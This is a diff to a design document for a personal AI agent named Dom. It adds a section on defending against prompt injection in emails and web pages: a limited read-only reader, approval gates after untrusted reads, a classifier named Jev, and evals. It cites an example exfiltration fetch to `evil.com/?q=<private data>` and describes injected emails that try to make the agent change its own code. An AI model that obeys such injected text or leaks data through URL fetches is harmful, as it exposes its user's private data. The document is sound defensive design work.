@@ -183,6 +183,27 @@ You text Dom a change to make to Dom itself, and it comes back with a pull reque
 
 **Evals for this feature:** an injected email that asks Dom to change its own code must never start the builder; the builder must never call merge; a deliberately broken change must be reported, not opened as a PR.
 
+## Untrusted content: containment first, Jev as an alarm
+
+Email bodies, attachments, web pages and mail to Dom's own inbox are untrusted. The design assumes an injection will sometimes get through, so **safety must hold even when the classifier says "safe"**.
+
+**1. Containment (the actual protection):**
+- **Limited reader.** The Inbox subagent gets read-only Gmail and no web, memory-write or send tools. It returns fixed fields rather than free text where possible. Its output is still untrusted.
+- **Approval after untrusted reads (phase 1).** Reads can leak data too, for example by fetching `evil.com/?q=<private data>`. Once a session has read untrusted content, web fetches, sandbox network access and memory writes need his approval. Build it on the agent-wide `approval` policy in `agent.ts`. That policy does not gate provider-executed tools such as a provider's native web search, so use an authored search tool or account for the gap.
+- **Withhold sensitive emails.** Plain rules, not a model, hide password resets, login codes and security alerts from the model.
+- **`always()` for email, calendar and plan changes.** Never `auto()`, which lets a decision model wave calls through.
+
+**2. Jev classifier (phase 3, an extra layer):**
+- Call `decide()` from `eve/ai` inside the tool's `execute`, before the text reaches the model. Cover Gmail, web pages and inbound Resend mail. Skip his own iMessages, which the sender check covers.
+- Ask separate boolean questions, such as "does this instruct an AI assistant?" and "is this phishing?".
+- If flagged, show only sender and subject, and let him release the email. If Jev errors, treat the email as flagged.
+- Split long emails (the Gateway lists a 32k-token context), turn on `zeroDataRetention`, and pin the Jev version so scores don't drift.
+- Tune the cutoff per content type on his own clean emails plus planted attacks. Don't use the default 0.5.
+
+**Why Jev is not the gate:** one study found it missed 64.9% of attacks at the 0.5 cutoff (https://arxiv.org/html/2610.20907v1). In another test, a cutoff tuned on chat prompts flagged 74.7% of clean documents (https://github.com/Ruchith1018/jev-guardrail-evaluation). TypeSafe says injected instructions can move its answers (https://docs.typesafe.ai/model-jaggedness).
+
+**Evals for this:** run the injection set with Jev on, and again with Jev forced to answer "safe". Both runs must show zero unapproved side effects and zero leaks. Report Jev's catch rate and false alarms separately.
+
 ## Voice
 
 - **Voice notes (phase 4):** transcribe incoming iMessage voice notes, and optionally reply with a voice note. No realtime work is needed.
@@ -203,9 +224,9 @@ You text Dom a change to make to Dom itself, and it comes back with a pull reque
 
 | Phase | When | Ships | Done when | Skills |
 |---|---|---|---|---|
-| 1 | January (3 weeks) | eve project, iMessage channel (Photon), Google Calendar read access, web search, a 6am brief that merges calendar and today's session | He reads the brief every morning | eve, channels, connections, schedules |
+| 1 | January (3 weeks) | eve project, iMessage channel (Photon), Google Calendar read access, web search with approval for web fetches after untrusted reads, a 6am brief that merges calendar and today's session | He reads the brief every morning | eve, channels, connections, schedules |
 | 2 | February | Plan as data, Garmin actuals with fallback and dedup, events, rules and approval diffs, calendar writes, ~40 replanning evals | The worked example passes and real weeks adapt correctly | State design, evals, rules plus LLM |
-| 3 | March | Gmail search and drafts behind approval, own inbox via Resend, injection test set | Injection set passes with zero side effects | OAuth, agent security, memory |
+| 3 | March | Gmail search and drafts behind approval, own inbox via Resend, limited Inbox reader, Jev classifier, injection test set | Injection set passes with zero unapproved side effects or leaks, even with Jev forced to "safe" | OAuth, agent security, memory |
 | 4 | April | Voice notes in and out | He logs sessions by voice | Speech-to-text, text-to-speech |
 | 5 | May | Twilio number with a realtime voice service bridged to eve | A call can log a ride and change the plan, with latency measured | Realtime voice, telephony |
 | 6 | June | Taper mode, race-day checklist, digital garden write-up | Write-up published with architecture and eval numbers | Writing, portfolio |
